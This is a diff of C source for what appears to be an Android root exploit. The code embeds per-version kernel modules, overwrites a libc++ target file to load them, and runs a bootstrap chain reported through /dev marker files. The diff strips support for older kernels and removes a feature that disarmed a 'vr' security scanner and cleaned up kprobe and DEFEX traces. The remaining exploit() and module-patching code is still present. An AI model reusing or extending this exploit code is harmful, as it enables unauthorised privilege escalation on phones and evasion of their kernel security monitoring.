@@ -15,7 +15,6 @@
 #include <sys/utsname.h>
 #include <netinet/in.h>
 #include <arpa/inet.h>
-#include <signal.h>
 #include "aes256.h"
 
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
@@ -26,8 +25,6 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
-static unsigned long long g_vr_off;   /* W1c funcs offset, 0 = stage off */
-static int g_vr_auto;                 /* W1c auto-resolve: ko derives offset from BTF */
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
@@ -245,16 +242,6 @@ extern uint32_t libcxx_ko_target_off;
 
 asm(
     ".section .rodata\n"
-    ".global dfroot_ko_12_5_10_start\n.global dfroot_ko_12_5_10_end\n"
-    "dfroot_ko_12_5_10_start:\n.incbin \"ko/dfroot-android12-5.10.ko\"\ndfroot_ko_12_5_10_end:\n"
-    ".global dfroot_ko_13_5_10_start\n.global dfroot_ko_13_5_10_end\n"
-    "dfroot_ko_13_5_10_start:\n.incbin \"ko/dfroot-android13-5.10.ko\"\ndfroot_ko_13_5_10_end:\n"
-    ".global dfroot_ko_13_5_15_start\n.global dfroot_ko_13_5_15_end\n"
-    "dfroot_ko_13_5_15_start:\n.incbin \"ko/dfroot-android13-5.15.ko\"\ndfroot_ko_13_5_15_end:\n"
-    ".global dfroot_ko_14_5_15_start\n.global dfroot_ko_14_5_15_end\n"
-    "dfroot_ko_14_5_15_start:\n.incbin \"ko/dfroot-android14-5.15.ko\"\ndfroot_ko_14_5_15_end:\n"
-    ".global dfroot_ko_14_6_1_start\n.global dfroot_ko_14_6_1_end\n"
-    "dfroot_ko_14_6_1_start:\n.incbin \"ko/dfroot-android14-6.1.ko\"\ndfroot_ko_14_6_1_end:\n"
     ".global dfroot_ko_15_6_6_start\n.global dfroot_ko_15_6_6_end\n"
     "dfroot_ko_15_6_6_start:\n.incbin \"ko/dfroot-android15-6.6.ko\"\ndfroot_ko_15_6_6_end:\n"
     ".global dfroot_ko_16_6_12_start\n.global dfroot_ko_16_6_12_end\n"
@@ -269,11 +256,6 @@ asm(
     "splice_helper_start:\n.incbin \"splicehelper\"\nsplice_helper_end:\n"
 );
 
-extern char dfroot_ko_12_5_10_start[], dfroot_ko_12_5_10_end[];
-extern char dfroot_ko_13_5_10_start[], dfroot_ko_13_5_10_end[];
-extern char dfroot_ko_13_5_15_start[], dfroot_ko_13_5_15_end[];
-extern char dfroot_ko_14_5_15_start[], dfroot_ko_14_5_15_end[];
-extern char dfroot_ko_14_6_1_start[],  dfroot_ko_14_6_1_end[];
 extern char dfroot_ko_15_6_6_start[],  dfroot_ko_15_6_6_end[];
 extern char dfroot_ko_16_6_12_start[], dfroot_ko_16_6_12_end[];
 extern char dfroot_ko_17_6_18_start[], dfroot_ko_17_6_18_end[];
@@ -283,11 +265,6 @@ struct KoImage { int android_release, kver_major, kver_minor; const char *start,
 
 static const struct KoImage *select_ko_image(int andr, int major, int minor) {
     static const struct KoImage imgs[] = {
-        {12, 5, 10, dfroot_ko_12_5_10_start, dfroot_ko_12_5_10_end},
-        {13, 5, 10, dfroot_ko_13_5_10_start, dfroot_ko_13_5_10_end},
-        {13, 5, 15, dfroot_ko_13_5_15_start, dfroot_ko_13_5_15_end},
-        {14, 5, 15, dfroot_ko_14_5_15_start, dfroot_ko_14_5_15_end},
-        {14, 6,  1, dfroot_ko_14_6_1_start,  dfroot_ko_14_6_1_end},
         {15, 6,  6, dfroot_ko_15_6_6_start,  dfroot_ko_15_6_6_end},
         {16, 6, 12, dfroot_ko_16_6_12_start, dfroot_ko_16_6_12_end},
         {17, 6, 18, dfroot_ko_17_6_18_start, dfroot_ko_17_6_18_end},
@@ -361,41 +338,6 @@ static int patch_ko(void) {
     size_t len;
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
-    /* W1c config: locate the DF_VR_MAGIC slot in the module image and write
-     * the user-supplied funcs offset right after it (df_vr_cfg[1]). The
-     * magic sits in a global volatile array, so its image offset is stable
-     * regardless of where the loader maps the module. */
-    if (g_vr_off || g_vr_auto) {
-        static const unsigned char magic[8] =
-            { 0x16, 0xFF, 0xC0, 0xDF, 0x16, 0xFF, 0xC0, 0xDF };
-        int done = 0, seen = 0;
-        static const unsigned char zero16[16] = { 0 };
-        for (size_t i = 0; i + 24 <= len && !done; i++) {
-            if (memcmp(buf + i, magic, 8) != 0)
-                continue;
-            /* The same 64-bit constant can live in .text as a movz/movk
-             * immediate pair. The real slot is the .data array, whose two
-             * following words are still zero - anything else is code. */
-            if (memcmp(buf + i + 8, zero16, 16) != 0) {
-                seen = 1;
-                continue;
-            }
-            {
-                unsigned long long v = g_vr_auto ? 0 : g_vr_off;
-                unsigned long long m = g_vr_auto ? 1 : 0;
-                memcpy(buf + i + 8, &v, 8);   /* cfg[1]: funcs offset */
-                memcpy(buf + i + 16, &m, 8);  /* cfg[2]: auto mode */
-                printf("vr: cfg patched (%s)\n",
-                       g_vr_auto ? "auto-resolve" : "funcs offset provided");
-                done = 1;
-            }
-        }
-        if (!done)
-            printf(seen ? "vr: WARNING - vr config slot looks patched already,"
-                          " W1c skipped\n"
-                        : "vr: WARNING - ko has no vr config slot, W1c skipped\n");
-    }
-
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
     free(buf);
@@ -514,8 +456,7 @@ static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
 
 static void usage(const char *argv0) {
     fprintf(stderr,
-            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX"
-            " [--vr-off N] [--vr-auto]\n", argv0);
+            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX\n", argv0);
 }
 
 static int setup(int argc, char **argv) {
@@ -534,20 +475,11 @@ static int setup(int argc, char **argv) {
             spi = (uint32_t)strtoul(argv[++i], NULL, 0);
         else if (!strcmp(a, "--aes-key") && i + 1 < argc)
             have_aes = hex_to_bytes(argv[++i], aes_key, sizeof(aes_key)) == 0;
-        else if (!strcmp(a, "--vr-off") && i + 1 < argc)
-            g_vr_off = strtoull(argv[++i], NULL, 0);  /* dec or 0x hex */
-        else if (!strcmp(a, "--vr-auto"))
-            g_vr_auto = 1;
         else { usage(argv[0]); return 2; }
     }
     if (!encap_port || !sender_port || !spi || !have_aes) {
         usage(argv[0]); return 2;
     }
-
-    if (g_vr_auto)
-        printf("vr funcs offset: auto-resolve (kernel BTF)\n");
-    else if (g_vr_off)
-        printf("vr funcs offset: %llu\n", g_vr_off);
 
     g_encap_port  = encap_port;
     g_sender_port = sender_port;
@@ -591,10 +523,6 @@ static int exploit(void) {
     } markers[] = {
         { "/dev/df",    "libc++: loading custom module",                    -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
-        { "/dev/dfvr0", "vr: sys_exit probe disarmed (funcs = NULL)",       -1 },
-        { "/dev/dfvre", "vr: ERROR - disarm failed, aborting before manager",      4 },
-        { "/dev/dfvra", "vr: auto-resolve ok",                                     -1 },
-        { "/dev/dfvrx", "vr: ERROR - auto-resolve failed, aborting before manager", 4 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
         { "/dev/dfm2",  "bootstrap: cloning zygote env",                    -1 },
@@ -622,14 +550,6 @@ static int exploit(void) {
     printf("timeout: ERROR - check logcat & dmesg\n");
 done:
     if (rc == 3) printf("patch: ERROR - failed to patch files\n");
-    if (rc == 4) {
-        /* W1c refused: bootstrap was renamed away, manager never launched.
-         * Unload the ko so no kprobe/defex residue faces the still-armed
-         * vr scanner; the app locks re-runs until reboot as usual. */
-        printf("vr: ERROR - root chain aborted (vr intact), unloading dfroot\n");
-        syscall(__NR_delete_module, "dfroot", O_NONBLOCK);
-    }
-
     return rc;
 }
 
